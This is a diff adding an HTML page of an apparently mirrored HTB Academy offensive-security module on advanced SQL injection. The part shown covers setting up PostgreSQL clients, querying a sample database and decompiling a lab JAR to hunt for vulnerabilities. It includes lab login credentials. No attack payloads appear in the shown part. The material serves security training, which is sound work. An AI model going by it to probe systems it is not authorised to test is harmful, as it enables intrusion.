@@ -1,0 +1,1221 @@
+<!doctype html>
+<html lang="id" data-theme="dark">
+<head>
+<meta charset="utf-8">
+<meta name="viewport" content="width=device-width, initial-scale=1">
+<meta name="color-scheme" content="dark light">
+<title>Advanced SQL Injections · HTB Academy Library</title>
+<meta name="description" content="In this module we will be exploring a few advanced SQL injection techniques as well as some PostgreSQL specific attacks from a white box approach . As this is an advanced module, an understanding of SQL syntax, SQL…">
+<link rel="icon" href="../../assets/img/favicon.svg" type="image/svg+xml">
+<link rel="preload" href="../../assets/fonts/inter.woff2" as="font" type="font/woff2" crossorigin>
+<link rel="preload" href="../../assets/fonts/space-grotesk.woff2" as="font" type="font/woff2" crossorigin>
+<link rel="stylesheet" href="../../assets/css/main.css">
+<link rel="stylesheet" href="../../assets/css/components.css">
+<link rel="stylesheet" href="../../assets/css/pages.css">
+<link rel="stylesheet" href="../../assets/css/article.css">
+<link rel="stylesheet" href="../../assets/css/responsive.css">
+<script>
+try{var t=localStorage.getItem('htb-portal-theme');if(t==='light'||t==='dark')document.documentElement.dataset.theme=t}catch(e){}
+</script>
+</head>
+<body class="page-module" data-base="../../" data-page="module">
+<a class="skip-link" href="#main">Lewati ke konten</a>
+<div class="app">
+  <aside class="sidebar" id="sidebar" aria-label="Navigasi utama">
+    <div class="sidebar-inner">
+      <a class="brand" href="../../index.html" aria-label="HTB Academy Library, dashboard">
+        <span class="brand-mark"><svg class="icon " viewBox="0 0 24 24" aria-hidden="true" focusable="false"><path d="M12 3 5 6v5c0 4.4 2.9 8.2 7 10 4.1-1.8 7-5.6 7-10V6z"/><path d="m9 12 2 2 4-4"/></svg><span class="brand-prompt">&gt;_</span></span>
+        <span class="brand-text"><strong>HTB Academy</strong><small>Learning Library</small></span>
+      </a>
+      <nav class="nav-main"><a href="../../index.html"><svg class="icon " viewBox="0 0 24 24" aria-hidden="true" focusable="false"><rect x="3" y="3" width="7" height="7"/><rect x="14" y="3" width="7" height="7"/><rect x="3" y="14" width="7" height="7"/><rect x="14" y="14" width="7" height="7"/></svg><span>Dashboard</span></a><a href="../../modules/"><svg class="icon " viewBox="0 0 24 24" aria-hidden="true" focusable="false"><path d="M4 5.5A2.5 2.5 0 0 1 6.5 3H20v15H6.5A2.5 2.5 0 0 0 4 20.5z"/><path d="M4 20.5A2.5 2.5 0 0 1 6.5 18H20"/></svg><span>Modul</span></a><a href="../../paths/"><svg class="icon " viewBox="0 0 24 24" aria-hidden="true" focusable="false"><circle cx="6" cy="19" r="2"/><circle cx="18" cy="5" r="2"/><path d="M8 19h5a3 3 0 0 0 3-3V8"/><path d="M6 17V9a4 4 0 0 1 4-4h2"/></svg><span>Learning Path</span></a><a href="../../bookmarks/"><svg class="icon " viewBox="0 0 24 24" aria-hidden="true" focusable="false"><path d="M6 3h12v18l-6-4-6 4z"/></svg><span>Bookmark</span></a></nav>
+      <div class="side-section">
+        <div class="side-label">Kategori</div>
+        <div class="side-cats"><a class="side-cat" href="../../modules/?category=defensive"><span class="cat-dot cat-defensive"></span>Defensive</a><a class="side-cat" href="../../modules/?category=offensive"><span class="cat-dot cat-offensive"></span>Offensive</a><a class="side-cat" href="../../modules/?category=general"><span class="cat-dot cat-general"></span>General</a><a class="side-cat" href="../../modules/?category=purple"><span class="cat-dot cat-purple"></span>Purple</a></div>
+      </div>
+      <div class="side-section side-paths">
+        <div class="side-label">Learning path</div>
+        <a class="side-link" href="../../paths/">Lihat semua path <svg class="icon " viewBox="0 0 24 24" aria-hidden="true" focusable="false"><path d="M5 12h14"/><path d="m13 6 6 6-6 6"/></svg></a>
+      </div>
+      <div class="sidebar-foot">
+        <div class="side-actions">
+          <button class="icon-btn" type="button" data-theme-toggle aria-label="Ganti tema"><svg class="icon theme-moon" viewBox="0 0 24 24" aria-hidden="true" focusable="false"><path d="M21 12.8A8.5 8.5 0 1 1 11.2 3a6.5 6.5 0 0 0 9.8 9.8z"/></svg><svg class="icon theme-sun" viewBox="0 0 24 24" aria-hidden="true" focusable="false"><circle cx="12" cy="12" r="4"/><path d="M12 2v2M12 20v2M4.9 4.9l1.4 1.4M17.7 17.7l1.4 1.4M2 12h2M20 12h2M4.9 19.1l1.4-1.4M17.7 6.3l1.4-1.4"/></svg></button>
+          <span class="local-badge"><span class="dot"></span> Bookmark tersimpan lokal</span>
+        </div>
+      </div>
+    </div>
+  </aside>
+  <div class="app-main">
+    <header class="topbar">
+      <button class="icon-btn menu-btn" type="button" data-menu-toggle aria-label="Buka navigasi" aria-controls="sidebar" aria-expanded="false"><svg class="icon " viewBox="0 0 24 24" aria-hidden="true" focusable="false"><path d="M4 7h16"/><path d="M4 12h16"/><path d="M4 17h16"/></svg></button>
+      <div class="topbar-title">Advanced SQL Injections</div>
+      <button class="search-trigger" type="button" data-search-open aria-label="Cari modul dan materi">
+        <svg class="icon " viewBox="0 0 24 24" aria-hidden="true" focusable="false"><circle cx="11" cy="11" r="7"/><path d="m20 20-4-4"/></svg><span>Cari modul atau materi…</span><kbd>Ctrl K</kbd>
+      </button>
+      <div class="topbar-right">
+        <button class="icon-btn" type="button" data-theme-toggle aria-label="Ganti tema"><svg class="icon theme-moon" viewBox="0 0 24 24" aria-hidden="true" focusable="false"><path d="M21 12.8A8.5 8.5 0 1 1 11.2 3a6.5 6.5 0 0 0 9.8 9.8z"/></svg><svg class="icon theme-sun" viewBox="0 0 24 24" aria-hidden="true" focusable="false"><circle cx="12" cy="12" r="4"/><path d="M12 2v2M12 20v2M4.9 4.9l1.4 1.4M17.7 17.7l1.4 1.4M2 12h2M20 12h2M4.9 19.1l1.4-1.4M17.7 6.3l1.4-1.4"/></svg></button>
+      </div>
+    </header>
+    <main id="main" class="main">
+<nav class="breadcrumb"><a href="../../index.html">Dashboard</a><svg class="icon " viewBox="0 0 24 24" aria-hidden="true" focusable="false"><path d="m6 9 6 6 6-6"/></svg><a href="../../modules/">Modul</a><svg class="icon " viewBox="0 0 24 24" aria-hidden="true" focusable="false"><path d="m6 9 6 6 6-6"/></svg><a href="../../modules/?category=offensive">Offensive</a><svg class="icon " viewBox="0 0 24 24" aria-hidden="true" focusable="false"><path d="m6 9 6 6 6-6"/></svg><span>Advanced SQL Injections</span></nav>
+
+<header class="module-hero">
+  <div class="module-hero-main">
+    <div class="module-badges"><a class="badge cat-path" href="../../modules/?path=crest-cct-app-preparation">CREST CCT APP Preparation</a><a class="badge cat-path" href="../../modules/?path=crest-cct-inf-preparation">CREST CCT INF Preparation</a><a class="badge cat-path" href="../../modules/?path=crest-cpsa-crt-preparation">CREST CPSA-CRT Preparation</a></div>
+    <h1>Advanced SQL Injections</h1>
+    <p class="module-summary">In this module we will be exploring a few advanced SQL injection techniques as well as some PostgreSQL specific attacks from a white box approach . As this is an advanced module, an understanding of SQL syntax, SQL…</p>
+    <div class="module-meta">
+      <span><svg class="icon " viewBox="0 0 24 24" aria-hidden="true" focusable="false"><path d="m12 2 9 5-9 5-9-5z"/><path d="m3 12 9 5 9-5"/><path d="m3 17 9 5 9-5"/></svg>12 bagian</span>
+      <span><svg class="icon " viewBox="0 0 24 24" aria-hidden="true" focusable="false"><circle cx="12" cy="12" r="9"/><path d="M12 7v5l3 2"/></svg>±44 menit</span>
+      <span><svg class="icon " viewBox="0 0 24 24" aria-hidden="true" focusable="false"><rect x="3" y="3" width="18" height="18" rx="2"/><circle cx="8.5" cy="8.5" r="1.5"/><path d="m21 15-5-5L5 21"/></svg>41 gambar</span>
+      <span><svg class="icon " viewBox="0 0 24 24" aria-hidden="true" focusable="false"><path d="M4 5.5A2.5 2.5 0 0 1 6.5 3H20v15H6.5A2.5 2.5 0 0 0 4 20.5z"/><path d="M4 20.5A2.5 2.5 0 0 1 6.5 18H20"/></svg>9.677 kata</span>
+    </div>
+    <div class="module-actions">
+      <button class="btn btn-primary" type="button" data-bookmark="advanced-sql-injections" aria-pressed="false"><svg class="icon " viewBox="0 0 24 24" aria-hidden="true" focusable="false"><path d="M6 3h12v18l-6-4-6 4z"/></svg> <span>Bookmark</span></button>
+      <a class="btn btn-ghost" href="../../downloads/advanced-sql-injections.md" download><svg class="icon " viewBox="0 0 24 24" aria-hidden="true" focusable="false"><path d="M12 3v12"/><path d="m7 10 5 5 5-5"/><path d="M4 21h16"/></svg> Unduh .md</a>
+      <button class="btn btn-ghost" type="button" data-print><svg class="icon " viewBox="0 0 24 24" aria-hidden="true" focusable="false"><path d="M6 9V3h12v6"/><rect x="4" y="9" width="16" height="8" rx="2"/><path d="M6 17h12v4H6z"/></svg> Cetak</button>
+    </div>
+  </div>
+</header>
+
+<div class="reading-layout">
+  <article class="article" id="article">
+    <section class="lesson" id="section-1" data-section="1"><div class="lesson-kicker">Bagian 01</div><h1>Introduction to PostgreSQL<a class="anchor" href="#section-1" aria-label="Tautan ke bagian ini">#</a></h1><div class="lesson-body"><h2 id="section-1-h2-1" class="anchored">Introduction</h2>
+<p>In this module we will be exploring a few <code>advanced SQL injection</code> techniques as well as some <a href="https://www.postgresql.org/" target="_blank" rel="noopener noreferrer">PostgreSQL</a>-specific attacks from a <code>white-box approach</code>. As this is an advanced module, an understanding of <a href="https://academy.hackthebox.com/module/details/33" target="_blank" rel="noopener noreferrer">SQL syntax, SQL injections</a> and <a href="https://academy.hackthebox.com/module/details/88" target="_blank" rel="noopener noreferrer">Python3</a> is expected to fully grasp the concepts explained. Although this module will focus on <code>PostgreSQL</code>, the same techniques can be adapted to work with other SQL variants, as it is a <a href="https://en.wikipedia.org/wiki/SQL" target="_blank" rel="noopener noreferrer">standardized</a> language.</p>
+<h2 id="section-1-h2-2" class="anchored">Interacting with PostgreSQL</h2>
+<p>Before we get into injection vulnerablities, let's take a moment to familiarize ourselves with two of the most common tools for interacting with <code>PostgreSQL</code> databases: <a href="https://www.postgresql.org/docs/current/app-psql.html" target="_blank" rel="noopener noreferrer">psql</a> and <a href="https://www.pgadmin.org/" target="_blank" rel="noopener noreferrer">pgAdmin4</a>.</p>
+<h4>psql (PostgreSQL Interactive Terminal)</h4>
+<p><a href="https://www.postgresql.org/docs/current/app-psql.html" target="_blank" rel="noopener noreferrer">psql</a> is a <code>command-line</code> tool for interacting with <code>PostgreSQL</code> databases that comes pre-packaged with the <code>PostgreSQL</code> server and works on <code>Linux</code> or <code>Windows</code>.</p>
+<p>You can install <code>psql</code> on a <code>Linux</code> distribution with this single command:</p>
+<div class="code-block"><div class="code-head"><span>shell</span><button class="copy-code" type="button" data-copy="" aria-label="Salin kode">Salin</button></div><pre><code class="hljs language-shell">sudo apt install postgresql-client-15
+</code></pre></div><div class="card bg-light">
+    <div class="card-body">
+        <p class="mb-0">Note: It's possible that the distribution of <code>Linux</code> you are running does not have version <code>15</code>. In that case, you can install version <code>13</code> and everything will work fine with minimally adapted steps.</p>
+    </div>
+</div>
+<p>To install <code>psql</code> on <code>Windows</code>, you should first download the <code>PostgreSQL</code> installer from <a href="https://www.postgresql.org/download/windows" target="_blank" rel="noopener noreferrer">postgresql.org</a> and then during the installation process unselect everything except for <code>Command Line Tools</code>.</p>
+<p><img class="md-image" src="../../assets/media/e0/e03e0b57162b4ce0.webp" alt="Setup window for selecting components to install. Options include PostgreSQL Server, pgAdmin 4, Stack Builder, and Command Line Tools (checked). Buttons for Back, Next, and Cancel." width="551" height="431" loading="lazy" decoding="async" data-full="../../assets/media/e0/e03e0b57162b4ce0.webp" data-caption="Setup window for selecting components to install. Options include PostgreSQL Server, pgAdmin 4, Stack Builder, and Command Line Tools (checked). Buttons for Back, Next, and Cancel."></p>
+<p>Once it's done installing, you may use <code>psql.exe</code> from the installation directory (<code>C:\Program Files\PostgreSQL\15\bin</code> by default) or you can add the directory to the system <code>PATH</code> variable to be able to use it from anywhere:</p>
+<p><img class="md-image" src="../../assets/media/60/6034a4934c18896e.webp" alt="Steps to edit environment variables in Windows." width="1415" height="711" loading="lazy" decoding="async" data-full="../../assets/media/60/6034a4934c18896e.webp" data-caption="Steps to edit environment variables in Windows."></p>
+<p>Once you've installed <code>psql</code> on your operating system of choice, you can connect to a <code>PostgreSQL</code> database with the following command:</p>
+<div class="code-block"><div class="code-head"><span>shell</span><button class="copy-code" type="button" data-copy="" aria-label="Salin kode">Salin</button></div><pre><code class="hljs language-shell">psql -h 127.0.0.1 [-p PORT] -U acdbuser acmecorp
+Password for user acdbuser: 
+psql (15.1 (Debian 15.1-1+b1), server 13.9 (Debian 13.9-0+deb11u1))
+SSL connection (protocol: TLSv1.3, cipher: TLS_AES_256_GCM_SHA384, compression: off)
+Type "help" for help.
+
+acmecorp=&gt;
+</code></pre></div><p>Once connected, you can list databases with the <code>\l</code> command or <code>\l+</code> for extended details.</p>
+<div class="code-block"><div class="code-head"><span>shell</span><button class="copy-code" type="button" data-copy="" aria-label="Salin kode">Salin</button></div><pre><code class="hljs language-shell">acmecorp=&gt; \l
+                                             List of databases
+   Name    |  Owner   | Encoding | Collate |  Ctype  | ICU Locale | Locale Provider |   Access privileges   
+-----------+----------+----------+---------+---------+------------+-----------------+-----------------------
+ acmecorp  | postgres | UTF8     | C.UTF-8 | C.UTF-8 |            | libc            | 
+ postgres  | postgres | UTF8     | C.UTF-8 | C.UTF-8 |            | libc            | 
+ template0 | postgres | UTF8     | C.UTF-8 | C.UTF-8 |            | libc            | =c/postgres          +
+           |          |          |         |         |            |                 | postgres=CTc/postgres
+ template1 | postgres | UTF8     | C.UTF-8 | C.UTF-8 |            | libc            | =c/postgres          +
+           |          |          |         |         |            |                 | postgres=CTc/postgres
+(4 rows)
+</code></pre></div><p>To switch to a database you can use the <code>\c &lt;DATABASE&gt;</code> command. In this case we are already in the <code>acmecorp</code> database.</p>
+<p>To list the tables in a database (after you've switched to it), you can use the <code>\dt</code> command or <code>\dt+</code> for extended information.</p>
+<div class="code-block"><div class="code-head"><span>shell</span><button class="copy-code" type="button" data-copy="" aria-label="Salin kode">Salin</button></div><pre><code class="hljs language-shell">acmecorp=&gt; \dt+
+                                        List of relations
+ Schema |    Name     | Type  |  Owner   | Persistence | Access method |    Size    | Description 
+--------+-------------+-------+----------+-------------+---------------+------------+-------------
+ public | departments | table | postgres | permanent   | heap          | 8192 bytes | 
+ public | dept_emp    | table | postgres | permanent   | heap          | 72 kB      | 
+ public | employees   | table | postgres | permanent   | heap          | 176 kB     | 
+ public | salaries    | table | postgres | permanent   | heap          | 72 kB      | 
+ public | titles      | table | postgres | permanent   | heap          | 80 kB      | 
+(5 rows)
+</code></pre></div><p>Last, but not least, you can query the database simply by entering the query and making sure it's terminated with a semicolon. Multi-line queries work as well.</p>
+<div class="code-block"><div class="code-head"><span>shell</span><button class="copy-code" type="button" data-copy="" aria-label="Salin kode">Salin</button></div><pre><code class="hljs language-shell">acmecorp=&gt; SELECT first_name, last_name, email FROM employees LIMIT 5;
+ first_name |  last_name  |           email           
+------------+-------------+---------------------------
+ Kathleen   | Flint       | knflint82@acme.corp
+ Henry      | Watson      | hywatson40@acme.corp
+ Ruth       | Perez       | rhperez84@acme.corp
+ Leon       | Tappin      | lntappin80@acme.corp
+ Donita     | Fairweather | dafairweather92@acme.corp
+(5 rows)
+</code></pre></div><h4>pgAdmin4</h4>
+<p><a href="https://www.pgadmin.org/" target="_blank" rel="noopener noreferrer">pgAdmin4</a> is a <code>GUI</code> application for interacting with <code>PostgreSQL</code> databases that works on <code>Linux</code> and <code>Windows</code>.</p>
+<p>To install <code>pgAdmin4</code> on <code>Linux</code>, run the following commands:</p>
+<div class="code-block"><div class="code-head"><span>shell</span><button class="copy-code" type="button" data-copy="" aria-label="Salin kode">Salin</button></div><pre><code class="hljs language-shell">curl -fsS https://www.pgadmin.org/static/packages_pgadmin_org.pub | sudo gpg --dearmor -o /usr/share/keyrings/packages-pgadmin-org.gpg
+sudo sh -c 'echo "deb [signed-by=/usr/share/keyrings/packages-pgadmin-org.gpg] https://ftp.postgresql.org/pub/pgadmin/pgadmin4/apt/$(lsb_release -cs) pgadmin4 main" &gt; /etc/apt/sources.list.d/pgadmin4.list &amp;&amp; apt update'
+sudo apt install pgadmin4
+</code></pre></div><div class="card bg-light">
+    <div class="card-body">
+        <p class="mb-0">Note: If you are using <code>Kali</code> or <code>ParrotOS</code> (like the <code>Pwnbox</code>), you will want to replace <code>$(lsb_release -cs)</code> in the second command with <code>bullseye</code>, otherwise the installation will fail.</p>
+    </div>
+</div>
+<p>To install <code>pgAdmin4</code> on <code>Windows</code> you can download the installer from <a href="https://www.pgadmin.org/download/pgadmin-4-windows/" target="_blank" rel="noopener noreferrer">pgadmin.org</a> and follow the installation steps, or you can reuse the installer we used to install <code>psql.exe</code>, just make sure the <code>pgAdmin4</code> option is checked this time in the installation process.</p>
+<p>The first time you launch <code>pgAdmin4</code> you will have to set a master password. This is simply to protect the credentials you will later use to connect to databases.</p>
+<p><img class="md-image" src="../../assets/media/15/15d75acc3e42f137.webp" alt="pgAdmin interface prompting to set a master password for securing and unlocking saved passwords and credentials. Input field with Cancel and OK buttons." width="1008" height="534" loading="lazy" decoding="async" data-full="../../assets/media/15/15d75acc3e42f137.webp" data-caption="pgAdmin interface prompting to set a master password for securing and unlocking saved passwords and credentials. Input field with Cancel and OK buttons."></p>
+<p>To connect to a <code>PostgreSQL</code> server, go to <code>Dashboard &gt; Add New Server</code>, fill out the details and press <code>Save</code>.</p>
+<p><img class="md-image" src="../../assets/media/61/6193b0203f89fdba.webp" alt="pgAdmin &quot;Register - Server&quot; window under the Connection tab. Fields for host name/address (127.0.0.1), port (5432), maintenance database, username, password, and options for Kerberos authentication and saving password. Close, Reset, and Save buttons." width="1003" height="621" loading="lazy" decoding="async" data-full="../../assets/media/61/6193b0203f89fdba.webp" data-caption="pgAdmin &quot;Register - Server&quot; window under the Connection tab. Fields for host name/address (127.0.0.1), port (5432), maintenance database, username, password, and options for Kerberos authentication and saving password. Close, Reset, and Save buttons."></p>
+<p>Once you've done that, you can access the <code>server</code> on the <code>left-hand side</code> under whatever name you chose. Viewing databases and tables is very intuitive with this graphic interface, and running queries is as simple as <code>right-clicking</code> on a <code>database</code> and selecting the <code>Query Tool</code>.</p>
+<p><img class="md-image" src="../../assets/media/d1/d11ed59da1b93dc5.webp" alt="pgAdmin interface showing a query on the &quot;acmecorp&quot; database. Query: SELECT * FROM employees WHERE LENGTH(username) > 15;. Data output displays employee details like ID, username, email, password, first name, and last name." width="1429" height="728" loading="lazy" decoding="async" data-full="../../assets/media/d1/d11ed59da1b93dc5.webp" data-caption="pgAdmin interface showing a query on the &quot;acmecorp&quot; database. Query: SELECT * FROM employees WHERE LENGTH(username) > 15;. Data output displays employee details like ID, username, email, password, first name, and last name."></p>
+<h2 id="section-1-h2-3" class="anchored">Practice</h2>
+<p>To finish off this section install <code>psql</code> or <code>pgAdmin4</code>, spawn and connect to the target database (<code>acmecorp</code>) with the credentials <code>acdbuser:AcmeCorp2023!</code>, and then answer the questions below.</p>
+</div></section>
+<section class="lesson" id="section-2" data-section="2"><div class="lesson-kicker">Bagian 02</div><h1>Decompiling Java Archives<a class="anchor" href="#section-2" aria-label="Tautan ke bagian ini">#</a></h1><div class="lesson-body"><h2 id="section-2-h2-1" class="anchored">Introduction</h2>
+<p>Imagine that we were contracted to perform a <code>white-box</code> security assessment on a target application named <code>BlueBird</code>, a <a href="https://spring.io/" target="_blank" rel="noopener noreferrer">Java Spring Boot </a> web application which uses <code>PostgreSQL</code> as its database.</p>
+<p><img class="md-image" src="../../assets/media/b0/b00076b1cfcd0474.webp" alt="Social media interface with a sidebar for navigation, a text box for posting, and a list of user posts. Trends include topics like Cross-Site Scripting and SQL Injection." width="1443" height="716" loading="lazy" decoding="async" data-full="../../assets/media/b0/b00076b1cfcd0474.webp" data-caption="Social media interface with a sidebar for navigation, a text box for posting, and a list of user posts. Trends include topics like Cross-Site Scripting and SQL Injection."></p>
+<p>We don't have access to <code>BlueBird's</code> source code, but we were given access to the compiled <a href="https://en.wikipedia.org/wiki/JAR_(file_format)" target="_blank" rel="noopener noreferrer">JAR</a> file which, if you aren't familiar with Java, is essentially a Java executable. Let's take a look at two tools we can use to decompile and retrieve <code>BlueBird's</code> source code from the <code>JAR</code> file so that we can start searching through it for vulnerablities.</p>
+<div class="card bg-light">
+    <div class="card-body">
+        <p class="mb-0">Note: It is assumed that you have <code>Java</code> installed on your machine. If you don't already have it, head on over to <a href="https://openjdk.org/" target="_blank" rel="noopener noreferrer">OpenJDK.org</a> and install the latest version.</p>
+    </div>
+</div>
+<h4>Testing VM</h4>
+<p>During this module you are given access to a <code>testing VM</code> which has the <code>BlueBird</code> JAR file, Java installed, and PostgreSQL installed and initialized.</p>
+<p>You may connect via SSH using the username <code>student</code> and password <code>academy.hackthebox.com</code>.</p>
+<p><code>BlueBird</code> application files are located in <code>/opt/bluebird</code>, as well as <code>PostgreSQL</code> log files (more on that in a later section).</p>
+<div class="code-block"><div class="code-head"><span>shell</span><button class="copy-code" type="button" data-copy="" aria-label="Salin kode">Salin</button></div><pre><code class="hljs language-shell"><span class="hljs-meta prompt_">/opt/bluebird$ </span><span class="language-bash"><span class="hljs-built_in">ls</span> <span class="hljs-attr">-lah</span></span>
+total 45M
+drwxr-xr-x 3 root root 4.0K Feb 28 15:07 .
+drwxr-xr-x 3 root root 4.0K Feb 28 11:22 ..
+-rwxr-xr-x 1 root root  45M Feb 28 11:24 BlueBird-0.0.1-SNAPSHOT.jar
+drwxrwxrwx 2 root root 4.0K Feb 28 15:19 pg_log
+-rwxr-xr-x 1 root root  319 Feb 28 11:35 serverInfo.sh
+</code></pre></div><p>Also in <code>/opt</code> is a folder named <code>Pass2</code> which contains <code>Pass2-1.0.3-SNAPSHOT.jar</code>. You can download this, but ignore it for now, it will be used in the skills assessment.</p>
+<p>The <code>student</code> user may run the following commands with <code>sudo</code>, so that you may restart the services if necessary.</p>
+<div class="code-block"><div class="code-head"><span>shell</span><button class="copy-code" type="button" data-copy="" aria-label="Salin kode">Salin</button></div><pre><code class="hljs language-shell">sudo -l
+Matching Defaults entries for student on bb01:
+    env_reset, mail_badpass, secure_path=/usr/local/sbin\:/usr/local/bin\:/usr/sbin\:/usr/bin\:/sbin\:/bin
+
+User student may run the following commands on bb01:
+    (ALL) NOPASSWD: /usr/bin/systemctl start bluebird
+    (ALL) NOPASSWD: /usr/bin/systemctl stop bluebird
+    (ALL) NOPASSWD: /usr/bin/systemctl start postgresql
+    (ALL) NOPASSWD: /usr/bin/systemctl stop postgresql
+</code></pre></div><h2 id="section-2-h2-2" class="anchored">Fernflower</h2>
+<p><a href="https://github.com/JetBrains/intellij-community/tree/master/plugins/java-decompiler/engine" target="_blank" rel="noopener noreferrer">Fernflower</a> is an open-source Java decompiler which is maintained by <a href="https://www.jetbrains.com/" target="_blank" rel="noopener noreferrer">JetBrains</a> and included in their <a href="https://www.jetbrains.com/idea/" target="_blank" rel="noopener noreferrer">IntelliJ IDEA</a> IDE. To use this tool, we first need to compile it.</p>
+<p>To avoid downloading all the unwanted/extra files in the <a href="https://github.com/JetBrains/intellij-community/tree/master/plugins/java-decompiler/engine" target="_blank" rel="noopener noreferrer">official repository</a>, we can clone an unofficial mirror of the specific folder containing Fernflower, including:</p>
+<ul>
+<li><a href="https://github.com/fesh0r/fernflower" target="_blank" rel="noopener noreferrer">github.com/fesh0r/fernflower</a></li>
+<li><a href="https://github.com/MinecraftForge/FernFlower" target="_blank" rel="noopener noreferrer">github.com/MinecraftForge/FernFlower</a></li>
+</ul>
+<p>So let's pick one of these and clone it:</p>
+<div class="code-block"><div class="code-head"><span>shell</span><button class="copy-code" type="button" data-copy="" aria-label="Salin kode">Salin</button></div><pre><code class="hljs language-shell">git clone https://github.com/fesh0r/fernflower.git
+Cloning into 'fernflower'...
+remote: Enumerating objects: 12680, done.
+remote: Counting objects: 100% (2795/2795), done.
+remote: Compressing objects: 100% (859/859), done.
+remote: Total 12680 (delta 1435), reused 2541 (delta 1297), pack-reused 9885
+Receiving objects: 100% (12680/12680), 6.39 MiB | 1.84 MiB/s, done.
+Resolving deltas: 100% (7209/7209), done.
+</code></pre></div><p>Once the repository has been cloned, enter its directory and use <a href="https://gradle.org/" target="_blank" rel="noopener noreferrer">Gradle</a> to build <code>Fernflower</code>.</p>
+<div class="card bg-light">
+    <div class="card-body">
+        <p class="mb-0">Note: Due to an update on September 1, 2025, Fernflower now uses JDK 21, disrupting the build process with JDK 17. To continue using JDK 17, clone the repository, navigate into the directory and run <code>git checkout c03cae7</code>.</p>
+    </div>
+</div>
+<div class="code-block"><div class="code-head"><span>shell</span><button class="copy-code" type="button" data-copy="" aria-label="Salin kode">Salin</button></div><pre><code class="hljs language-shell">./gradlew build
+Picked up _JAVA_OPTIONS: -Dawt.useSystemAAFontSettings=on -Dswing.aatext=true
+
+Welcome to Gradle 7.5.1!
+
+Here are the highlights of this release:
+ - Support for Java 18
+ - Support for building with Groovy 4
+ - Much more responsive continuous builds
+ - Improved diagnostics for dependency resolution
+
+For more details see https://docs.gradle.org/7.5.1/release-notes.html
+
+Starting a Gradle Daemon (subsequent builds will be faster)
+<span class="hljs-meta prompt_">
+&gt; </span><span class="language-bash">Task :<span class="hljs-built_in">test</span></span>
+Picked up _JAVA_OPTIONS: -Dawt.useSystemAAFontSettings=on -Dswing.aatext=true
+
+BUILD SUCCESSFUL in 20s
+4 actionable tasks: 4 executed
+</code></pre></div><p><code>Gradle</code> was able to build <code>Fernflower</code> successfully because the <code>JDK</code> version on the system matched the one used to develop <code>Fernflower</code> (specifically, <code>JDK 17</code>), however, when trying to build it on a machine with a non-matching <code>JDK</code> version, we will get the following error:</p>
+<div class="code-block"><div class="code-head"><span>shell</span><button class="copy-code" type="button" data-copy="" aria-label="Salin kode">Salin</button></div><pre><code class="hljs language-shell">./gradlew build
+
+Downloading https://services.gradle.org/distributions/gradle-7.5.1-bin.zip
+
+&lt;SNIP&gt;
+
+Starting a Gradle Daemon (subsequent builds will be faster)
+<span class="hljs-meta prompt_">&gt; </span><span class="language-bash">Task :compileJava FAILED</span>
+
+FAILURE: Build failed with an exception.
+
+* What went wrong:
+Execution failed for task ':compileJava'.
+<span class="hljs-meta prompt_">&gt; </span><span class="language-bash">error: invalid <span class="hljs-built_in">source</span> release: 17</span>
+
+* Try:
+<span class="hljs-meta prompt_">&gt; </span><span class="language-bash">Run with <span class="hljs-attr">--stacktrace</span> option to get the stack trace.</span>
+<span class="hljs-meta prompt_">&gt; </span><span class="language-bash">Run with <span class="hljs-attr">--info</span> or <span class="hljs-attr">--debug</span> option to get more <span class="hljs-built_in">log</span> output.</span>
+<span class="hljs-meta prompt_">&gt; </span><span class="language-bash">Run with <span class="hljs-attr">--scan</span> to get full insights.</span>
+
+* Get more help at https://help.gradle.org
+
+BUILD FAILED in 15s
+1 actionable task: 1 executed
+</code></pre></div><p>To resolve this issue, we need to use <code>apt</code> to install <code>openjdk-17-jdk</code>:</p>
+<div class="code-block"><div class="code-head"><span>shell</span><button class="copy-code" type="button" data-copy="" aria-label="Salin kode">Salin</button></div><pre><code class="hljs language-shell">sudo apt install openjdk-17-jdk
+
+Reading package lists... Done
+Building dependency tree... Done
+Reading state information... Done
+The following packages were automatically installed and are no longer required:
+  libgit2-1.1 libmbedcrypto3 libmbedtls12 libmbedx509-0 libstd-rust-1.48 libstd-rust-dev linux-kbuild-5.18 rust-gdb
+Use 'sudo apt autoremove' to remove them.
+The following additional packages will be installed:
+  openjdk-17-jdk-headless openjdk-17-jre openjdk-17-jre-headless
+Suggested packages:
+  openjdk-17-demo openjdk-17-source visualvm fonts-ipafont-gothic fonts-ipafont-mincho fonts-wqy-microhei | fonts-wqy-zenhei fonts-indic
+The following NEW packages will be installed:
+  openjdk-17-jdk openjdk-17-jdk-headless
+The following packages will be upgraded:
+  openjdk-17-jre openjdk-17-jre-headless
+2 upgraded, 2 newly installed, 0 to remove and 106 not upgraded.
+Need to get 278 MB of archives.
+After this operation, 244 MB of additional disk space will be used.
+Do you want to continue? [Y/n] Y
+
+&lt;SNIP&gt;
+</code></pre></div><p>Afterward, we need to set it as the default <code>JDK</code> for our system, to do so, first we need to know the path to <code>JDK 17</code> using <code>update-java-alternative</code> along with the <code>--list</code> flag:</p>
+<div class="code-block"><div class="code-head"><span>shell</span><button class="copy-code" type="button" data-copy="" aria-label="Salin kode">Salin</button></div><pre><code class="hljs language-shell">sudo update-java-alternatives --list
+
+java-1.11.0-openjdk-amd64      1111       /usr/lib/jvm/java-1.11.0-openjdk-amd64
+java-1.13.0-openjdk-amd64      1311       /usr/lib/jvm/java-1.13.0-openjdk-amd64
+java-1.17.0-openjdk-amd64      1711       /usr/lib/jvm/java-1.17.0-openjdk-amd64
+</code></pre></div><p>The path is <code>/usr/lib/jvm/java-1.17.0-openjdk-amd64</code>, thus, we now need to set it as the default with <code>update-java-alternative</code> along with the <code>--set</code> flag:</p>
+<div class="code-block"><div class="code-head"><span>shell</span><button class="copy-code" type="button" data-copy="" aria-label="Salin kode">Salin</button></div><pre><code class="hljs language-shell">sudo update-java-alternatives --set /usr/lib/jvm/java-1.17.0-openjdk-amd64
+</code></pre></div><p>Trying to build <code>Fernflower</code> again, we will notice that the error disappears as the issue got resolved.</p>
+<p>Once <code>Gradle</code> is done, <code>Fernflower</code> should have been compiled into a <code>JAR</code> file located at <code>build/libs/fernflower.jar</code>. We can use this to decompile <code>BlueBird</code> like this (make sure <code>out</code> is a real folder):</p>
+<div class="code-block"><div class="code-head"><span>shell</span><button class="copy-code" type="button" data-copy="" aria-label="Salin kode">Salin</button></div><pre><code class="hljs language-shell">java -jar fernflower.jar BlueBird-0.0.1-SNAPSHOT.jar out
+Picked up _JAVA_OPTIONS: -Dawt.useSystemAAFontSettings=on -Dswing.aatext=true
+INFO:  Decompiling class org/springframework/boot/loader/ClassPathIndexFile
+INFO:  ... done
